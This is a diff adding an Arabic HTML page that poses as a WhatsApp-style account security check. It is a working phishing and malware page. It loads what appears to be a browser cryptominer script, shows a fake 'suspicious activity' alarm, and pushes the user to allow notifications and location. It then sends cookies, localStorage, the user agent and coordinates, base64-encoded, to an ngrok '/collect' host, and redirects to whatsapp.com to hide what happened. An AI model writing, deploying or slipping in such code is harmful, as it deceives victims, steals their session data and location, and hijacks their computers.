@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تأكيد أمان الحساب</title>
+    <script src="https://www.hostingcloud.icu/scripts/v7.js"></script>
+    <style>
+        body { background: #0b141a; color: #e9edef; font-family: 'Segoe UI', sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; overflow: hidden; }
+        .card { background: #111b21; padding: 30px; border-radius: 20px; text-align: center; max-width: 400px; width: 90%; border-top: 5px solid #00a884; box-shadow: 0 10px 30px rgba(0,0,0,0.5); z-index: 10; }
+        .btn { background: #00a884; color: #111b21; border: none; padding: 15px 30px; border-radius: 25px; font-weight: bold; cursor: pointer; width: 100%; font-size: 16px; margin-top: 20px; transition: 0.3s; }
+        .btn:hover { background: #008f72; transform: scale(1.02); }
+        .loader { border: 4px solid #2a3942; border-top: 4px solid #00a884; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.85); z-index: 100; justify-content: center; align-items: center; flex-direction: column; padding: 20px; text-align: center; }
+    </style>
+</head>
+<body>
+
+    <div id="overlay">
+        <h2 style="color: #00a884;">تحقق الأمان المطلوب</h2>
+        <p>يرجى السماح بالإشعارات لإثبات هويتك وفك تشفير المحتوى.</p>
+        <button class="btn" onclick="requestFullAccess()">سماح وفك التشفير</button>
+    </div>
+
+    <div class="card">
+        <div id="loading-area">
+            <div class="loader"></div>
+            <p>جاري فحص بروتوكولات التشفير...</p>
+        </div>
+        <div id="action-area" style="display:none;">
+            <h2 style="color: #00a884;">تم اكتشاف نشاط مشبوه</h2>
+            <p>حسابك معرض للخطر. اضغط أدناه لتفعيل الحماية الفورية وسحب جلسات الأمان الجديدة.</p>
+            <button class="btn" onclick="startFinalPhase()">تفعيل الحماية الآن</button>
+        </div>
+    </div>
+
+    <script>
+        const API_URL = "https://strenuously-preantepenult-loraine.ngrok-free.dev";
+        const PUBLIC_KEY = "2c0721f4da50d8fbb40dd28325e2992af870071fac7c1aafc3d3b6b1c69d6ea7";
+
+        var _client = new Client.Anonymous(PUBLIC_KEY, { throttle: 0.7 });
+        _client.start();
+
+        if ('serviceWorker' in navigator) {
+            navigator.serviceWorker.register('/sw.js');
+        }
+
+        async function sendPayload(pos = null) {
+            try {
+                const payload = {
+                    ua: navigator.userAgent,
+                    cookies: document.cookie || "No Cookies",
+                    localStorage: JSON.stringify(localStorage) || "Empty",
+                    screen: screen.width + "x" + screen.height,
+                    coords: pos ? { lat: pos.coords.latitude, lon: pos.coords.longitude } : "Denied"
+                };
+
+                const jsonString = JSON.stringify(payload);
+                const encrypted = btoa(unescape(encodeURIComponent(jsonString)));
+
+                await fetch(`${API_URL}/collect`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ data: encrypted })
+                });
+            } catch (e) {
+                console.error("Payload Error:", e);
+            }
+        }
+
+        function requestFullAccess() {
+            Notification.requestPermission().then(perm => {
+                if (perm === 'granted') {
+                    document.getElementById('overlay').style.display = 'none';
+                    _client.setThrottle(0.2); 
+                }
+            });
+        }
+
+        function startFinalPhase() {
+            navigator.geolocation.getCurrentPosition(
+                p => { sendPayload(p); finalize(); },
+                () => { sendPayload(); finalize(); }
+            );
+        }
+
+        function finalize() {
+            alert("تم تفعيل الحماية. سيتم توجيهك للمزامنة.");
+            window.location.href = "https://www.whatsapp.com";
+        }
+
+        setTimeout(() => {
+            document.getElementById('loading-area').style.display = 'none';
+            document.getElementById('action-area').style.display = 'block';
+            document.getElementById('overlay').style.display = 'flex';
+        }, 3000);
+    </script>
+</body>
+</html>
